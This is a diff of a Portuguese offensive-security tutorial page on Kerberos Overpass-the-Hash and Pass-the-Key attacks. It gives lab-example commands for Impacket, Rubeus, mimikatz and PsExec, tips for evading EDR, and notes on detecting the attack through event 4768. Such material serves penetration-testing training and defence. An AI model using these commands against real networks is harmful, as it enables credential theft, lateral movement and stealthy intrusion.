@@ -1,96 +1,111 @@
-# Over Pass the Hash/Pass the Key
+# <span class="translation-source-anchor" id="over-pass-the-hashpass-the-key"></span>Overpass the Hash/Pass the Key
 
 {{#include ../../banners/hacktricks-training.md}}
 
 
-## Overpass The Hash/Pass The Key (PTK)
+## Overpass the Hash/Pass the Key (PTK)
 
-O ataque **Overpass The Hash/Pass The Key (PTK)** foi projetado para ambientes nos quais o protocolo NTLM tradicional é restrito e a autenticação Kerberos tem precedência. Esse ataque utiliza o hash NTLM ou as chaves AES de um usuário para solicitar tickets Kerberos, permitindo acesso não autorizado a recursos dentro de uma rede.
+O ataque **Overpass the Hash/Pass the Key (PTK)** foi projetado para ambientes onde o protocolo NTLM tradicional é restrito e a autenticação Kerberos tem precedência. Esse ataque aproveita o hash NTLM ou as chaves AES de um usuário para solicitar tickets Kerberos, permitindo acesso não autorizado a recursos na rede.
 
-Estritamente falando:
+Em termos estritos:
 
-- **Over-Pass-the-Hash** geralmente significa transformar o **hash NT** em um TGT Kerberos por meio da chave Kerberos **RC4-HMAC**.
-- **Pass-the-Key** é a versão mais genérica, na qual você já possui uma chave Kerberos, como **AES128/AES256**, e solicita um TGT diretamente com ela.
+- **Over-Pass-the-Hash** geralmente significa transformar o **hash NT** em um TGT Kerberos usando a chave Kerberos **RC4-HMAC** .
+- **Pass-the-Key** é a versão mais genérica, em que você já possui uma chave Kerberos, como **AES128/AES256** , e solicita um TGT diretamente com ela.
 
-Essa diferença é importante em ambientes hardened: se o **RC4 estiver desabilitado** ou não for mais assumido pelo KDC, o **hash NT sozinho não será suficiente** e você precisará de uma **chave AES** (ou da senha em texto claro para derivá-la).
+Essa diferença importa em ambientes reforçados: se **RC4 estiver desativado** ou não for mais considerado pelo KDC, o **hash NT, sozinho, não é suficiente** e você precisa de uma **chave AES** (ou da senha em texto simples para derivá-la).
 
-Para executar esse ataque, a etapa inicial envolve obter o hash NTLM ou a senha da conta do usuário-alvo. Depois de obter essas informações, é possível obter um Ticket Granting Ticket (TGT) para a conta, permitindo que o atacante acesse serviços ou máquinas aos quais o usuário tem permissões.
+Para executar esse ataque, a etapa inicial consiste em obter o hash NTLM ou a senha da conta do usuário-alvo. Depois de obter essas informações, é possível conseguir um Ticket Granting Ticket (TGT) para a conta, permitindo que o invasor acesse serviços ou máquinas para os quais o usuário tem permissões.
 
 O processo pode ser iniciado com os seguintes comandos:<sup>[[1]](#references)</sup>
+
 ```bash
 python getTGT.py -dc-ip 10.10.10.10 jurassic.park/velociraptor -hashes :2a3de7fe356ee524cc9f3d579f2e0aa7
 export KRB5CCNAME=/root/impacket-examples/velociraptor.ccache
 python psexec.py jurassic.park/velociraptor@labwws02.jurassic.park -k -no-pass
 ```
-Para cenários que exigem AES256, a opção `-aesKey [AES key]` pode ser utilizada:<sup>[[1]](#references)</sup>
+
+Em situações que exigem AES256, pode-se usar a opção `-aesKey [AES key]`:<sup>[[1]](#references)</sup>
+
 ```bash
 python getTGT.py -dc-ip 10.10.10.10 jurassic.park/velociraptor -aesKey <AES256_HEX>
 export KRB5CCNAME=velociraptor.ccache
 python wmiexec.py -k -no-pass jurassic.park/velociraptor@labwws02.jurassic.park
 ```
-`getTGT.py` também suporta solicitar um **service ticket** diretamente por meio de um AS-REQ com `-service <SPN>`, o que pode ser útil quando você quer um ticket para um SPN específico sem uma solicitação TGS-REQ adicional:
+
+O `getTGT.py` também permite solicitar um **ticket de serviço diretamente por meio de um AS-REQ** com `-service <SPN>`, o que pode ser útil quando você precisa de um ticket para um SPN específico sem um TGS-REQ adicional:
+
 ```bash
 python getTGT.py -dc-ip 10.10.10.10 -aesKey <AES256_HEX> -service cifs/labwws02.jurassic.park jurassic.park/velociraptor
 ```
-Além disso, o ticket obtido pode ser usado com várias ferramentas, incluindo `smbexec.py` ou `wmiexec.py`, ampliando o escopo do ataque.
 
-Problemas encontrados, como _PyAsn1Error_ ou _KDC cannot find the name_, geralmente são resolvidos atualizando a biblioteca Impacket ou usando o hostname em vez do endereço IP, garantindo a compatibilidade com o Kerberos KDC.
+Além disso, o ticket obtido pode ser usado com várias ferramentas, incluindo `smbexec.py` ou `wmiexec.py`, ampliando o alcance do ataque.
 
-Uma sequência de comandos alternativa usando Rubeus.exe demonstra outra faceta dessa técnica:<sup>[[1]](#references)</sup>
+Problemas como _PyAsn1Error_ ou _KDC cannot find the name_ geralmente são resolvidos atualizando a biblioteca Impacket ou usando o nome do host em vez do endereço IP, garantindo a compatibilidade com o KDC Kerberos.
+
+Uma sequência de comandos alternativa com Rubeus.exe demonstra outro aspecto dessa técnica:<sup>[[1]](#references)</sup>
+
 ```bash
 .\Rubeus.exe asktgt /domain:jurassic.park /user:velociraptor /rc4:2a3de7fe356ee524cc9f3d579f2e0aa7 /ptt
 .\PsExec.exe -accepteula \\labwws02.jurassic.park cmd
 ```
-Este método espelha a abordagem **Pass the Key**, com foco em assumir o controle e utilizar o ticket diretamente para fins de autenticação. Na prática:
 
-- `Rubeus asktgt` envia o **raw Kerberos AS-REQ/AS-REP** por si só e **não** precisa de privilégios de administrador, a menos que você queira direcionar outra sessão de logon com `/luid` ou criar uma separada com `/createnetonly`.<sup>[[2]](#references)</sup>
-- `mimikatz sekurlsa::pth` aplica patches no material de credenciais de uma sessão de logon e, portanto, **acessa o LSASS**, o que geralmente exige administrador local ou `SYSTEM` e gera mais ruído do ponto de vista de um EDR.
+Esse método espelha a abordagem **Pass the Key** , com foco em assumir o controle do ticket e utilizá-lo diretamente para fins de autenticação. Na prática:
+
+- `Rubeus asktgt` envia a própria **AS-REQ/AS-REP Kerberos bruta** e **não** precisa de direitos de administrador, a menos que você queira direcionar outra sessão de logon com `/luid` ou criar uma separada com `/createnetonly`.<sup>[[2]](#references)</sup>
+- `mimikatz sekurlsa::pth` injeta material de credenciais em uma sessão de logon e, portanto, **acessa o LSASS**, o que geralmente exige privilégios de administrador local ou `SYSTEM` e gera mais ruído do ponto de vista do EDR.
 
 Exemplos com Mimikatz:
+
 ```bash
 sekurlsa::pth /user:velociraptor /domain:jurassic.park /ntlm:2a3de7fe356ee524cc9f3d579f2e0aa7 /run:cmd.exe
 sekurlsa::pth /user:velociraptor /domain:jurassic.park /aes256:<AES256_HEX> /run:cmd.exe
 ```
-Para estar em conformidade com a segurança operacional e usar AES256, o seguinte comando pode ser aplicado:
+
+Para atender aos requisitos de segurança operacional e usar AES256, pode-se executar o seguinte comando:
+
 ```bash
 .\Rubeus.exe asktgt /user:<USERNAME> /domain:<DOMAIN> /aes256:HASH /nowrap /opsec
 ```
-`/opsec` é relevante porque o tráfego gerado pelo Rubeus difere ligeiramente do Kerberos nativo do Windows. Observe também que `/opsec` foi projetado para tráfego **AES256**; usá-lo com RC4 geralmente exige `/force`, o que anula grande parte do objetivo, pois **RC4 em domínios modernos já é um forte indicador**.
 
-## Notas de detecção
+`/opsec` é relevante porque o tráfego gerado pelo Rubeus difere ligeiramente do Kerberos nativo do Windows. Observe também que `/opsec` se destina ao tráfego **AES256** ; usá-lo com RC4 geralmente exige `/force`, o que anula boa parte do propósito, pois **o RC4 em domínios modernos é, por si só, um forte indicador**.
 
-Cada solicitação de TGT gera o **evento `4768`** no DC. Nas versões atuais do Windows, esse evento contém mais campos úteis do que os mencionados em writeups antigos:
+## <span class="translation-source-anchor" id="detection-notes"></span>Notas sobre detecção
 
-- `TicketEncryptionType` informa qual enctype foi usado para o TGT emitido. Os valores típicos são `0x17` para **RC4-HMAC**, `0x11` para **AES128** e `0x12` para **AES256**.<sup>[[3]](#references)</sup>
-- Os eventos atualizados também expõem `SessionKeyEncryptionType`, `PreAuthEncryptionType` e os enctypes anunciados pelo cliente, o que ajuda a distinguir a **dependência real de RC4** de padrões legados confusos.
-- A presença de `0x17` em um ambiente moderno é uma boa indicação de que a conta, o host ou o caminho de fallback do KDC ainda permite RC4 e, portanto, é mais favorável ao Over-Pass-the-Hash baseado em NT hash.
+Cada solicitação de TGT gera o **evento `4768`** no DC. Nas versões atuais do Windows, esse evento contém mais campos úteis do que os mencionados em publicações antigas:
 
-A Microsoft vem reduzindo progressivamente o comportamento padrão de RC4 desde as atualizações de hardening do Kerberos de novembro de 2022, e a orientação publicada atualmente é **remover RC4 como o enctype assumido por padrão para AD DCs até o final do segundo trimestre de 2026**. De uma perspectiva ofensiva, isso significa que **Pass-the-Key com AES** é cada vez mais o caminho confiável, enquanto o OpTH clássico **baseado apenas em NT hash** continuará falhando com mais frequência em ambientes hardened.<sup>[[3]](#references)</sup>
+- `TicketEncryptionType` informa qual tipo de criptografia foi usado para o TGT emitido. Os valores típicos são `0x17` para **RC4-HMAC**, `0x11` para **AES128** e `0x12` para **AES256**.<sup>[[3]](#references)</sup>
+- Os eventos atualizados também expõem `SessionKeyEncryptionType`, `PreAuthEncryptionType` e os tipos de criptografia anunciados pelo cliente, o que ajuda a distinguir a **dependência real de RC4** de padrões legados confusos.
+- Encontrar `0x17` em um ambiente moderno é um bom indício de que a conta, o host ou o caminho de fallback do KDC ainda permite RC4 e, portanto, favorece o Over-Pass-the-Hash baseado em hash NT.
 
-Para obter mais detalhes sobre os tipos de criptografia do Kerberos e o comportamento relacionado ao ticketing, consulte:
+A Microsoft vem reduzindo progressivamente o comportamento de usar RC4 por padrão desde as atualizações de fortalecimento do Kerberos de novembro de 2022, e a orientação publicada atualmente é **remover o RC4 como tipo de criptografia presumido por padrão para os DCs do AD até o fim do segundo trimestre de 2026**. Do ponto de vista ofensivo, isso significa que o **Pass-the-Key com AES** é cada vez mais o caminho confiável, enquanto o **OpTH clássico somente com hash NT** continuará falhando com mais frequência em ambientes reforçados.<sup>[[3]](#references)</sup>
+
+Para mais detalhes sobre tipos de criptografia do Kerberos e o comportamento relacionado aos tíquetes, consulte:
 
 {{#ref}}
 kerberos-authentication.md
 {{#endref}}
 
-## Versão mais furtiva
+## <span class="translation-source-anchor" id="stealthier-version"></span>Versão mais furtiva
 
 > [!WARNING]
-> Cada sessão de logon só pode ter um TGT ativo por vez, portanto, tenha cuidado.
+> Cada sessão de logon só pode ter um TGT ativo por vez, então tome cuidado.
 
 1. Crie uma nova sessão de logon com **`make_token`** do Cobalt Strike.
 2. Em seguida, use o Rubeus para gerar um TGT para a nova sessão de logon sem afetar a existente.
 
-Você pode obter um isolamento semelhante diretamente com o Rubeus usando uma sessão de **logon type 9** sacrificial:
+Você pode obter um isolamento semelhante diretamente no Rubeus com uma sessão descartável de **tipo de logon 9** :
+
 ```bash
 .\Rubeus.exe asktgt /user:<USERNAME> /domain:<DOMAIN> /aes256:<AES256_HEX> /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
 ```
-Isso evita sobrescrever o TGT da sessão atual e geralmente é mais seguro do que importar o ticket para sua sessão de logon existente.
 
-## Referências
+Isso evita sobrescrever o TGT da sessão atual e geralmente é mais seguro do que importar o tíquete para a sessão de logon existente.
 
-- [1] [Tarlogic - Kerberos (II): ¿Cómo atacar Kerberos?](https://www.tarlogic.com/es/blog/como-atacar-kerberos/)
-- [2] [GhostPack - Rubeus (GitHub repository)](https://github.com/GhostPack/Rubeus)
+## <span class="translation-source-anchor" id="references"></span>Referências
+
+- [1] [Tarlogic - Kerberos (II): Como atacar o Kerberos?](https://www.tarlogic.com/blog/how-to-attack-kerberos/)
+- [2] [GhostPack - Rubeus (repositório do GitHub)](https://github.com/GhostPack/Rubeus)
 - [3] [Microsoft Learn - Detectar e corrigir o uso de RC4 no Kerberos](https://learn.microsoft.com/en-us/windows-server/security/kerberos/detect-remediate-rc4-kerberos)
 
 {{#include ../../banners/hacktricks-training.md}}
+
